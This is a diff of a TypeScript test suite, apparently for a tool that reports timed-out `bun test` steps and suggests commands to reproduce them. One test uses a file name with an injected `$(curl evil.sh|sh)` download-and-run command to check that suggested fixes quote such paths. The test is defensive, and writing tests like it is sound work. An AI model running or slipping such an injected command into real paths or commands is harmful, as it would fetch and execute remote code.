@@ -135,6 +135,17 @@ describe('stalledRun · a parallel run', () => {
     expect(stalledRun({ command: PARALLEL, output, gateStops })?.stuck).toEqual([a, b, d]);
   });
 
+  test('one that selects by a filter is read by the same stops, never by its last header', () => {
+    // The last header is of a file that had finished; the other worker's hung before it printed one.
+    const [a = '', b = '', c = ''] = FILES;
+    const run = {
+      command: ['bun', 'test', '--parallel=2', '.test.'],
+      output: `${printed(a, b)}\n${crash(c)}`,
+    };
+    expect(stalledRun({ ...run, gateStops: [c] })?.stuck).toEqual([c]);
+    expect(stalledRun(run)?.stuck).toEqual([]);
+  });
+
   test('only the gate’s own stops are named: an earlier SIGKILL is the run’s own crash', () => {
     const [a = '', b = '', c = '', d = ''] = FILES;
     // An OOM kill of c's worker before the deadline, then the gate stopping the two still running.
@@ -174,6 +185,17 @@ describe('stalledRun · a serial run', () => {
       output: 'app/a.live.test.ts:\n(fail) drops a row [5000ms]',
     });
     expect(run?.stuck).toEqual([]);
+    // Nor one with a summary behind it, the run's own or a test's, or right below a line of bun's.
+    const over =
+      'app/a.live.test.ts:\n(pass) one [1ms]\napp/b.live.test.ts:\nRan 1 test across 1 file.';
+    const command = ['bun', 'test', '.live.test.'];
+    expect(stalledRun({ command, output: over })?.stuck).toEqual([]);
+    expect(stalledRun({ command, output: over.replace(/Ran.*/, '') })?.stuck).toEqual([
+      'app/a.live.test.ts',
+    ]);
+    // It prints the name of a file that writes a text as well, and that one may have finished.
+    const text = 'app/a.live.test.ts:\nlistening on 3000';
+    expect(stalledRun({ command, output: text })?.stuck).toEqual([]);
   });
 
   test('anything that is not a settled `bun test` is not read', () => {
@@ -199,19 +221,14 @@ describe('stepTimeoutFinding', () => {
       'bun run verify',
     );
     expect(finding.code).toBe('X_VERIFY_STEP_TIMEOUT');
-    expect(finding.cause).toStartWith(
+    expect(finding.cause).toBe(
       'step "unit" did not finish within its 480000 ms deadline, so it was stopped and 2 process(es) it had started were killed; still running when it was stopped: packages/a/src/b.test.ts (bun test --parallel=3 --update-timings)',
     );
-    expect(finding.cause).toEndWith(
-      '; 0 of 4 files had finished: 0 passed, 0 failed, 0 skipped; 1 interrupted; 0 never started; 3 unknown',
-    );
-    expect(finding.fix).toStartWith('bun run verify --only unit --json');
+    expect(finding.fix).toStartWith('bun test ./packages/a/src/b.test.ts   # ');
+    expect(finding.fix).toContain('the whole step: bun run verify --only unit --json');
     expect(finding.fix).toContain('"stepTimeoutMs": { "unit": <milliseconds> }');
     expect(finding.at).toBeUndefined();
-    // Finding.meta is a Record<string, JsonValue>: assert through a JSON round trip (what a
-    // `--json` reader sees), so FILES[i]'s `string | undefined` is narrowed by the check itself.
-    const meta = JSON.parse(JSON.stringify(finding.meta)) as Record<string, unknown>;
-    expect(meta).toMatchObject({
+    expect(finding.meta).toEqual({
       step: 'unit',
       deadlineMs: 480_000,
       declaredMs: 480_000,
@@ -229,15 +246,7 @@ describe('stepTimeoutFinding', () => {
         },
       ],
       finished: { runs: 0, slowestMs: 0 },
-      fileOutcomes: [
-        { path: FILES[0], status: 'unknown' },
-        { path: FILES[1], status: 'interrupted' },
-        { path: FILES[2], status: 'unknown' },
-        { path: FILES[3], status: 'unknown' },
-      ],
     });
-    expect(meta['killed']).toEqual(finding.meta?.['killed']);
-    expect(Object.keys(meta).sort()).toEqual(Object.keys(finding.meta ?? {}).sort());
   });
 
   test('a path a shell would split is quoted in the fix', () => {
@@ -246,7 +255,6 @@ describe('stepTimeoutFinding', () => {
       'unit',
       { ms: 1_000, declaredMs: 1_000 },
       expiry({
-        selectedFiles: [file],
         inFlight: [
           {
             command: ['bun', 'test', '--parallel=2', file],
@@ -266,7 +274,6 @@ describe('stepTimeoutFinding', () => {
       'unit',
       { ms: 1_000, declaredMs: 1_000 },
       expiry({
-        selectedFiles: [hostile],
         inFlight: [
           {
             command: ['bun', 'test', '--parallel=2', hostile],
@@ -280,17 +287,17 @@ describe('stepTimeoutFinding', () => {
     expect(finding.fix).toStartWith("bun test './src/$(curl evil.sh|sh).test.ts'   # ");
   });
 
-  test('no file named: the run itself did not exit, and the step is the reproduction', () => {
+  test('no file named: that is all that is said, and the step is the reproduction', () => {
     const finding = stepTimeoutFinding(
       'unit',
       { ms: 480_000, declaredMs: 480_000 },
       expiry({ inFlight: [{ command: PARALLEL, output: printed(...FILES) }] }),
       'x verify',
     );
-    expect(finding.cause).toContain(
-      '; its running "bun test --parallel=3 --update-timings" named no file still in flight, so the run itself did not exit; 0 of 4 files had finished: 0 passed, 0 failed, 0 skipped; 0 interrupted; 0 never started; 4 unknown',
+    expect(finding.cause).toEndWith(
+      '; its running "bun test --parallel=3 --update-timings" named no file still in flight',
     );
-    expect(finding.fix).toStartWith('x verify --only unit --json');
+    expect(finding.fix).toStartWith('x verify --only unit --json   # reproduce it alone');
     expect(finding.at).toBeUndefined();
   });
 
@@ -358,9 +365,7 @@ describe('stepTimeoutFinding', () => {
     expect(finding.code).toBe('X_VERIFY_STEP_TIMEOUT');
     expect(finding.cause).toContain('did not finish within its 3000000 ms deadline');
     expect(finding.cause).toContain('it was not hung');
-    expect(finding.cause).toContain(
-      '; the stop interrupted 2 file(s); 0 of 4 files had finished: 0 passed, 0 failed, 0 skipped; 2 interrupted; 0 never started; 2 unknown',
-    );
+    expect(finding.cause).toEndWith('; the stop interrupted 2 file(s)');
     expect(finding.cause).not.toContain('still running when it was stopped');
     for (const file of FILES) {
       expect(finding.cause).not.toContain(file);
@@ -389,14 +394,8 @@ describe('stepTimeoutFinding', () => {
       },
       'x verify',
     );
-    expect(finding.cause).toContain(
-      'named no file still in flight, so the run itself did not exit',
-    );
-    expect(finding.cause).toContain('after 400 s');
-    expect(finding.cause).toContain(
-      '; 0 of 1 files had finished: 0 passed, 0 failed, 0 skipped; 0 interrupted; 0 never started; 1 unknown',
-    );
-    expect(finding.fix).toStartWith('x verify --only unit --json   # reproduce it alone;');
+    expect(finding.cause).toEndWith('named no file still in flight after 400 s');
+    expect(finding.fix).toStartWith('x verify --only unit --json   # reproduce it alone');
   });
 
   test('a step hung in this process: nothing in flight, and the step is still the reproduction', () => {
@@ -445,8 +444,7 @@ describe('stepTimeoutFinding', () => {
 
   test('a serial run’s last header stays a hang lead in `stuck`: no worker was stopped', () => {
     const command = ['bun', 'test', '.live.test.'];
-    const output =
-      'app/a.live.test.ts:\n(fail) one\n(pass) two\n\napp/b.live.test.ts:\n(pass) first';
+    const output = 'app/a.live.test.ts:\n(pass) one [1ms]\n\napp/b.live.test.ts:';
     const finding = stepTimeoutFinding(
       'live',
       { ms: 480_000, declaredMs: 480_000 },
@@ -458,11 +456,6 @@ describe('stepTimeoutFinding', () => {
     const [run] = (finding.meta as StepTimeoutMeta).inFlight;
     expect(run?.stuck).toEqual(['app/b.live.test.ts']);
     expect(run?.interrupted).toBeUndefined();
-    expect(finding.meta?.['fileOutcomes']).toEqual([
-      { path: 'app/a.live.test.ts', status: 'finished', verdict: 'failed' },
-      { path: 'app/b.live.test.ts', status: 'interrupted' },
-    ]);
-    expect(finding.fix).toStartWith('x verify --only live --json');
   });
 
   test('a deadline stretched to a slow machine says so, and by how much', () => {
